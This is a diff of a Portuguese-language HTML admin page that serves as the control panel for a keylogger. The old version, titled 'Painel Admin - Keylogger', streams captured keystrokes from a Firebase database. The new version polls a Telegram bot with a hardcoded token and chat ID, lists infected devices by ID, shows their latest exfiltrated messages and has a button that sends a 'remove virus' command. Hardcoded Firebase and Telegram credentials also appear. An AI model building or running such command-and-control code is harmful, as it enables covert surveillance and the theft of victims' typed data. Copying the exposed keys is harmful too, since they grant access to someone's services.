@@ -2,50 +2,72 @@
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <title>Painel Admin - Keylogger</title>
+    <title>Painel Admin - Telegram Direct</title>
     <style>
-        body { font-family: monospace; background: #1e1e1e; color: #0f0; padding: 20px; }
-        .log-entry { border-bottom: 1px solid #333; padding: 10px; margin-bottom: 5px; word-break: break-all; }
+        body { font-family: monospace; background: #111; color: #0f0; padding: 20px; }
+        .user-card { border: 1px solid #444; padding: 10px; margin-bottom: 10px; background: #222; }
+        .log { border-bottom: 1px dashed #555; padding: 5px; margin-top: 5px; font-size: 0.9em; }
+        button { background: #0f0; color: #000; border: none; padding: 5px 10px; cursor: pointer; }
         h2 { color: #fff; }
     </style>
 </head>
 <body>
-    <h2>📡 PAINEL DE DADOS AO VIVO</h2>
-    <div id="logs"></div>
-
-    <!-- Importando Firebase (Gratuito) -->
-    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
-    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+    <h2>📡 PAINEL DE DISPOSITIVOS</h2>
+    <div id="users-list"></div>
 
     <script>
-        // --- CONFIGURAÇÃO DO FIREBASE (GRÁTIS) ---
-        // Crie um projeto gratuito em firebase.google.com e cole suas chaves aqui:
-        onst firebaseConfig = {
-  apiKey: "AIzaSyCD5FlHfIr3GfbDHDIO9A-rTrW1HP3BoSo",
-  authDomain: "meupainel-4e0ba.firebaseapp.com",
-  databaseURL: "https://meupainel-4e0ba-default-rtdb.firebaseio.com",
-  projectId: "meupainel-4e0ba",
-  storageBucket: "meupainel-4e0ba.firebasestorage.app",
-  messagingSenderId: "565776632578",
-  appId: "1:565776632578:web:e8e498fe50ea9fd57f901b"
-};
+        const TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
+        const CHAT_ID = '7321413202'; 
 
-        firebase.initializeApp(firebaseConfig);
-        const db = firebase.database();
+        // Função para buscar logs recentes (simulação de histórico)
+        async function getLogs() {
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${TOKEN}/getUpdates`);
+                const data = await response.json();
+                
+                const usersList = document.getElementById('users-list');
+                usersList.innerHTML = ''; // Limpa a lista
 
-        // Ouvindo mudanças em tempo real
-        const logsDiv = document.getElementById('logs');
-        
-        db.ref('keylog').on('child_added', (snapshot) => {
-            const data = snapshot.val();
-            const time = new Date().toLocaleTimeString();
-            
-            const div = document.createElement('div');
-            div.className = 'log-entry';
-            div.innerHTML = `<strong>[${time}]</strong> ${data}<br>`;
-            
-            logsDiv.prepend(div); // Adiciona no topo
-        });
+                // Filtra apenas as mensagens que contêm nosso ID único
+                const messages = data.result.filter(update => update.message && update.message.text.includes('🆔 ID:'));
+                
+                const uniqueUsers = [...new Set(messages.map(m => m.message.text.split('\n')[0]))];
+
+                uniqueUsers.forEach(userId => {
+                    const card = document.createElement('div');
+                    card.className = 'user-card';
+                    
+                    // Pega a última mensagem desse ID
+                    const lastMsg = messages.find(m => m.message.text.startsWith(userId)).message.text;
+                    
+                    card.innerHTML = `
+                        <strong>${userId}</strong>
+                        <div class="log">${lastMsg.replace(userId, '').replace('📩 MENSAGEM:', '')}</div>
+                        <button onclick="enviarComando('${userId}', 'VIRUS REMOVIDO')">TIRAR VÍRUS</button>
+                    `;
+                    usersList.appendChild(card);
+                });
+            } catch (err) {
+                console.error("Erro ao buscar logs:", err);
+            }
+        }
+
+        // Função para enviar comando (ex: tirar vírus)
+        function enviarComando(chatId, msg) {
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: chatId, // Nota: Se o chat_id for o mesmo para todos, use o CHAT_ID fixo
+                    text: `🛠️ COMANDO: ${msg}`
+                })
+            });
+            alert(`Comando enviado para ${chatId}`);
+        }
+
+        // Atualiza o painel a cada 5 segundos
+        setInterval(getLogs, 5000);
+        getLogs();
     </script>
 </body>
 </html>
